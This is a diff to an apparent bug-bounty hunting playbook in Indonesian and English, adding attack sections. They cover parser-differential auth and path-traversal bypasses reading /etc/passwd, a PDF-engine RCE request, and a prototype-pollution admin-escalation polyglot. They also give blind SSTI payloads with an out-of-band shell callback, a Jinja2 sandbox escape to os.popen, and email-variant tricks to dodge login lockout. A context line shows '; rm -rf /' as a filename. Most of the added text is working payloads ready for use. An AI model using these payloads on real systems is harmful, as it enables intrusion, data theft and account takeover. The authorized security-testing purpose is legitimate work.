@@ -96,6 +96,16 @@ def get_order(order_id):
 > ditandai "protected". Lihat `hunt-core` §0I-2, `hunt-checklist` M12,
 > `security-arsenal` §403, dan `/bypass-403`. `401→404/405` = peta, bukan HIT.
 
+### Parser-differential auth bypass (2026)
+
+- **Static-extension:** `GET /UserInfo.aspx?refID=1` → 401, tetapi
+  `GET /UserInfo.aspx?refID=1/.css` → 200 + mass PII. Filter melihat `.css`
+  sebagai static asset; router tetap memproses endpoint.
+- **Dot-segment:** `/../../etc/passwd` → 400, tetapi
+  `/.&./.&./.&./etc/passwd` → 200. Perlakukan sebagai empirical bypass.
+- Varian + verdict lengkap: `hunt-parser-bypass` §1–2; baris M12 di
+  `hunt-checklist`; payload di `security-arsenal` §401/403.
+
 ### The Sibling Rule
 ```
 /api/admin/users  → has auth middleware
@@ -456,6 +466,33 @@ filename=shell.phtml, shell.pHp, shell.php5   → extension variants
 | ZIP slip | `../../../etc/passwd` in archive | Validate extracted paths |
 | Filename injection | `; rm -rf /` in filename | Sanitize + use UUID names |
 
+### Metadata / description / filename → PDF engine RCE
+
+Developer biasanya hanya memvalidasi ekstensi. Metadata, description,
+filename, alt-text, dan `Content-Disposition` bisa masuk ke PDF engine /
+template:
+
+```http
+POST /forms/pdfengines/metadata/write HTTP/2
+Content-Type: multipart/form-data; boundary=...
+
+--...
+Content-Disposition: form-data; name="files"; filename="dark.pdf"
+Content-Type: application/pdf
+%PDF-1.4
+...
+--...
+Content-Disposition: form-data; name="metadata"
+
+{"Title":"...","n-Title":${PDFVersion};${_=qx(id)}"}
+--...
+```
+
+Response metadata PDF berisi `uid=1001(...)` = **RCE** (contoh Gotenberg).
+Uji juga EXIF, SVG/DOCX XML, filename, description, alt-text.
+Error-based/blind OOB; jangan unggah file berbahaya.
+Detail: `hunt-parser-bypass` §6.
+
 ### Magic Bytes Reference
 
 | Type | Hex |
@@ -726,6 +763,20 @@ token = jwt.encode({"sub": "admin", "role": "admin"}, pub_key, algorithm="HS256"
 // URL: ?__proto__[isAdmin]=true&__proto__[role]=superadmin
 ```
 
+**Polyglot one-shot (2026, @BRuteLogic):**
+```json
+{"__proto__":{"path":"/brutepp","brutepp":"brutepp","isAdmin":true,"role":"admin"},"constructor":{"prototype":{"path":"/brutepp","brutepp":"brutepp","isAdmin":true,"role":"admin"}}}
+```
+- `path` → mem-pollute cookie `Path`; `Set-Cookie: ...; Path=/brutepp` =
+  zero false positive.
+- `brutepp` junk key → muncul di response/`for..in` = confirmed.
+- `__proto__` + `constructor.prototype` = dua jalur; filter biasanya hanya
+  memblokir satu.
+- `isAdmin`/`role` → endpoint gated flip dari public ke admin.
+- `sessions[token]` → prototype lookup bisa memalsukan session.
+- Root: `merge(config, req.body)`; CVE-2019-7609 Kibana (CVSS 10).
+- Chain lengkap: `hunt-parser-bypass` §5, `hunt-nodejs` Phase 2–3.
+
 ### CORS Exploitation
 ```bash
 # Test: reflected origin + credentials
@@ -782,16 +833,37 @@ PUT /api/user/email
 
 ## 14. SSTI — SERVER-SIDE TEMPLATE INJECTION
 > Easy to detect, high payout ($2K–$8K). Direct path to RCE.
+> **Skill lengkap:** `hunt-ssti` (recon sink → fingerprint → blind → RCE →
+> WAF bypass). Bagian ini ringkasan operasional.
+
+### High-value sinks (jangan cuma search bar)
+- Email/notification builder: invite subject, signature, campaign body.
+- PDF/invoice/report exporter: billing address, company name, receipt note.
+- Legacy SSR/CMS page builder: custom theme, bio page, 404/error route.
+- Webhook/workflow formatter: Slack/Jira payload template, CSV header.
+- AI prompt/agent wrapper: custom system instruction (Jinja2/Liquid).
+- Recon signal: UI hints “Use `{{first_name}}` to personalize”.
 
 ### Detection Payloads (try all)
 ```
-{{7*7}}          → 49 = Jinja2 / Twig
-${7*7}           → 49 = Freemarker / Velocity
-<%= 7*7 %>       → 49 = ERB (Ruby)
-#{7*7}           → 49 = Mako
-*{7*7}           → 49 = Spring Thymeleaf
+${{<%[%'"}}%\   ← polyglot
+{{7*7}}          → 49 = Jinja2 / Twig (ambiguous)
 {{7*'7'}}        → 7777777 = Jinja2 (not Twig)
+{{7*'7'}}        → 49 = Twig (PHP coercion)
+${7*7}           → 49 = Freemarker / Velocity / Thymeleaf / Smarty / Mako
+<%= 7*7 %>       → 49 = ERB (Ruby) / EJS (Node)
+#{7*7}           → 49 = Mako / Ruby Slim / Pug
+*{7*7}           → 49 = Spring Thymeleaf
 ```
+**False positive:** `{{7*7}}` in Angular/Vue SPA = CSTI, not SSTI.
+
+### Blind SSTI (async worker / email / PDF)
+- Escape: `}}}{{7*7}}{{`
+- Time: `{{range(10000000)|list}}` (Jinja2), `#set($x=1..9999999)` (Velocity)
+- OOB: `{{''.__class__.__mro__[1].__subclasses__()[X]('nslookup UNIQUE.oast.pro',shell=True)}}`
+- Error: `{{1/0}}` → 500 `ZeroDivisionError`
+- Check your own inbox on password-reset & team-invite templates (202 =
+  bukan bukti).
 
 ### RCE Payloads
 
@@ -809,6 +881,16 @@ ${7*7}           → 49 = Freemarker / Velocity
 ```ruby
 <%= `id` %>
 ```
+
+### Sandbox / WAF bypass (Jinja2)
+Blocked `__init__`, `os`, `popen`:
+```jinja
+{{cycler|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')['os']['popen']('id')|attr('read')()}}
+```
+Or move blocked strings to a query param: `?c=__init__` +
+`{{cycler|attr(request.args.c)}}` → 200 OK `uid=33(www-data)`.
+Other tricks: `|attr`, hex/unicode escapes, string concat, `lipsum.__globals__`,
+`cycler`, `joiner`, `namespace`, `request`.
 
 ### Where to Test
 ```
@@ -963,6 +1045,13 @@ ffuf -u "https://target.com/api/verify-otp" \
   -fc 400,429 -t 5
 # -t 5 (slow down) — aggressive rates get 429 or ban
 ```
+
+**Lockout normalization bypass (2026):** rate limiter menghitung string email
+mentah, sedangkan account lookup menormalkan. Varian
+`victim+1@example.com`, `victim(1)@example.com`, `VICTIM@example.com`,
+`v.i.c.t.i.m@example.com`, `victim(x9)@example.com` bisa memberi kuota baru
+untuk akun yang sama. Bounded; buktikan counter terpisah, jangan brute-force
+massal. Detail: `hunt-parser-bypass` §4.
 
 ### Pattern 2: OTP Not Invalidated After Use
 ```
@@ -1337,6 +1426,16 @@ read, load, src, url, dir, folder, resource, name, lang, theme, pdf, log
 # ffuf the traversal depth + encoding quickly
 ffuf -u "https://target/view?file=FUZZ" -w traversal-payloads.txt -mr "root:x:0:0"
 ```
+
+**Parser-differential traversal (2026):**
+
+```
+?file=/.&./.&./.&./.&./.&./etc/passwd   # klasik 400, ini 200 (Apache)
+?file=....//....//etc/passwd
+?file=..;/..;/etc/passwd
+```
+
+Detail + varian: `hunt-parser-bypass` §2.
 Signals that an LFI is actually RCE-able (chase these): PHP `X-Powered-By`/`.php` URLs (filter chain + wrappers), reachable `access.log` (log poison), an upload feature on the same host (`.user.ini`/`.htaccess` + image polyglot), `session.upload_progress` or readable `sess_*` files (session inclusion).
 
 ### Escalation to RCE
